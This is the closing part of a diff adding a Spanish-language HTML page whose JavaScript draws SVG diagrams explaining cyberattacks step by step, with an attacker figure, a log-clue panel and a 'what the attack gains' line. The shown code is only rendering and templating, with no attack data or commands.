+      <line class="str" x1="93" y1="276" x2="91" y2="294"/>
+      <circle class="aglet" cx="91" cy="296" r="1.8"/>
+      <line class="str" x1="107" y1="276" x2="109" y2="292"/>
+      <circle class="aglet" cx="109" cy="294" r="1.8"/>
+      <polygon class="lscr" points="60,268 140,268 134,306 66,306"/>
+      <polygon class="scr-in" points="64,272 136,272 131,302 69,302"/>
+      <rect class="code c1" x="74" y="278" width="46" height="3"/>
+      <rect class="code c2" x="74" y="285" width="32" height="3"/>
+      <rect class="code c3" x="74" y="292" width="52" height="3"/>
+      <polygon class="lbase" points="52,306 148,306 154,316 46,316"/>
+      ${keys1}${keys2}
+      <path class="arm" d="M62,278 Q44,294 68,306"/>
+      <path class="arm" d="M138,278 Q156,294 132,306"/>
+      <ellipse class="hand h1" cx="76"  cy="305" rx="8" ry="4"/>
+      <ellipse class="hand h2" cx="124" cy="305" rx="8" ry="4"/>
+      <g class="mug">
+        <path class="steam s1" d="M159,296 q3,-4 0,-8 q-3,-4 0,-8"/>
+        <path class="steam s2" d="M166,296 q3,-4 0,-8 q-3,-4 0,-8"/>
+        <rect class="mugb" x="155" y="300" width="14" height="16" rx="2"/>
+        <path class="mugh" d="M169,304 q6,2 0,8"/>
+      </g>
+    </g>
+    <text class="hacklbl" x="100" y="372">el atacante, desde su compu</text>`;
+}
+function logViewer(a) {
+  const base = [282, 299, 316];
+  const hlY = base[a.pista.hl];
+  const lines = a.pista.log.map((t, i) =>
+    `<text class="lg ${i === a.pista.hl ? "hl" : ""}" x="206" y="${base[i]}">${esc(t)}</text>`).join("");
+  return `
+    <polygon class="pbox" points="206,246 740,246 750,256 750,386 740,396 206,396 196,386 196,256"/>
+    <text class="pl" x="206" y="266">PISTA: ASÍ SE VE EN LOS LOGS</text>
+    <text class="pfile" x="742" y="266">▸ ${esc(a.pista.file)}</text>
+    <rect class="loghl" x="202" y="${hlY - 12}" width="544" height="15" rx="2"/>
+    ${lines}
+    <text class="pn" x="206" y="340">Qué mirar: ${esc(a.pista.note)}</text>
+    <line class="psep" x1="206" y1="354" x2="740" y2="354"/>
+    <text class="lootl" x="206" y="376">LO QUE GANA EL ATAQUE:</text>
+    <text class="lootv" x="392" y="376">${esc(a.loot)}</text>
+    <circle class="lootdot" cx="734" cy="372" r="5"/>`;
+}
+function diagram(a) {
+  const xs = [15, 203, 391, 579];
+  const malCx = xs[a.mal] + 83;
+  return `
+  <svg class="dg" viewBox="0 0 760 450" xmlns="http://www.w3.org/2000/svg">
+    <text class="lbl" x="16" y="32">CÓMO OCURRE — PASO A PASO</text>
+    <text class="cat" x="744" y="32">${a.cat}</text>
+    <line class="ar" x1="184" y1="133" x2="200" y2="133"/>
+    <line class="ar" x1="372" y1="133" x2="388" y2="133"/>
+    <line class="ar" x1="560" y1="133" x2="576" y2="133"/>
+    <circle class="pk p1" cx="186" cy="133" r="6"/>
+    <circle class="pk p2" cx="374" cy="133" r="6"/>
+    <circle class="pk p3" cx="562" cy="133" r="6"/>
+    ${xs.map((x, i) => phase(x, a.steps[i], i, a.mal)).join("")}
+    <line class="con" x1="${malCx}" y1="216" x2="470" y2="246"/>
+    ${logViewer(a)}
+    ${hacker()}
+    <text class="cap" x="16" y="430">${esc(a.cap)}</text>
+  </svg>`;
+}
+function render() {
+  document.getElementById("grid").innerHTML = ATK.map(a => `
+  <div class="card">
+    <h2><span class="n">${a.n}</span>${esc(a.name)}</h2>
+    <p class="tag">${esc(a.tag)}</p>
+    <p class="plain"><span class="lblp">EN POCAS PALABRAS</span>${esc(a.plain)}</p>
+    ${diagram(a)}
+  </div>`).join("");
+}
+render();
+const __tgl = document.getElementById("gifToggle");
+if (__tgl && __tgl.addEventListener) {
+  __tgl.addEventListener("change", (e) => { useGif = e.target.checked; render(); });
+}
+</script>
+</body>
+</html>
